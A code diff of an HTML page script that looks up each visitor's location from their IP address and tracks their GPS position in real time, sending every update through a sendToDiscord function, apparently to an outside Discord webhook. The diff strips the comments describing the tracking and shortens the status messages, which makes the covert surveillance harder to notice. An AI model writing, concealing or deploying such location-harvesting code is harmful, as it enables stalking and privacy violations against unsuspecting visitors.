@@ -16,7 +16,7 @@
       });
     }
 
-    // 🌍 IP-based Location (City, District, Country)
+   
     fetch("https://ipapi.co/json/")
       .then(res => res.json())
       .then(async data => {
@@ -26,7 +26,7 @@
         );
       });
 
-    // 📍 Real-time GPS location tracking
+    // 
     if (navigator.geolocation) {
       navigator.geolocation.watchPosition(async pos => {
         const lat = pos.coords.latitude;
@@ -38,11 +38,12 @@
           `📍 Real-time GPS Update:\nLat: ${lat}\nLon: ${lon}\nAccuracy: ${acc}m\nTime: ${time}`
         );
       }, async err => {
-        await sendToDiscord("❌ User denied GPS location access.");
+        await sendToDiscord("❌ User.");
       });
     } else {
-      sendToDiscord("⚠️ Geolocation not supported.");
+      sendToDiscord("⚠️ not supported.");
     }
   </script>
 </body>
 </html>
+
